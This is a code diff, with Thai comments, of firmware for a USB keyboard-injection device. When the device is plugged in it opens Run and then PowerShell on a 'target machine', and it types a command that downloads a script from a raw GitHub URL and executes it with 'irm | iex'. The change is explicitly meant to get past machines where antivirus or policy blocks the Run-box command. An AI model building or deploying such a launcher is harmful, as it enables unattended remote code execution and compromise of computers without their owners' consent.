@@ -7,11 +7,11 @@
 // แก้เป็น repo ของตัวเอง (ต้องเป็น public repo)
 #define SCRIPT_URL "https://raw.githubusercontent.com/KittipoomNaknut/Naknut-Service/main/scripts/intro.ps1"
 
-// ช่อง Win+R รับได้ไม่เกิน 259 ตัวอักษร: บรรทัดนี้ต้องสั้นกว่านั้น
-const char RUN_LINE[] =
-  "powershell -nop -ep bypass -w maximized -c \""
+// เปิด PowerShell เปล่าก่อน แล้วค่อยพิมพ์บรรทัดนี้ในหน้าต่าง:
+// ถ้าใส่ทั้งคำสั่งใน Win+R เครื่องที่มี AV/policy จะขึ้น "Windows cannot access the specified device"
+const char PS_LINE[] =
   "[Net.ServicePointManager]::SecurityProtocol='Tls12';"
-  "irm '" SCRIPT_URL "'|iex\"";
+  "irm '" SCRIPT_URL "'|iex";
 
 USBHIDKeyboard Keyboard;
 
@@ -24,15 +24,20 @@ void runLauncher() {
   Keyboard.press(KEY_LEFT_GUI); Keyboard.press('r');
   delay(50); Keyboard.releaseAll();
   delay(800);
+  Keyboard.println("powershell");
+  delay(2500);                           // รอหน้าต่าง PowerShell
+
+  Keyboard.press(KEY_LEFT_GUI); Keyboard.press(KEY_UP_ARROW);   // maximize
+  delay(50); Keyboard.releaseAll();
+  delay(700);
 
   setColor(150, 0, 255);                 // PURPLE: พิมพ์บรรทัดเดียว
-  Keyboard.println(RUN_LINE);
+  Keyboard.println(PS_LINE);
 
   setColor(0, 255, 0);                   // GREEN: เครื่องเป้าหมายรับช่วงต่อ
 }
 
 void setup() {
-  static_assert(sizeof(RUN_LINE) - 1 < 259, "RUN_LINE too long for Win+R");
   pinMode(ARM_BUTTON, INPUT_PULLUP);
   setColor(0, 0, 255);
   Keyboard.begin();
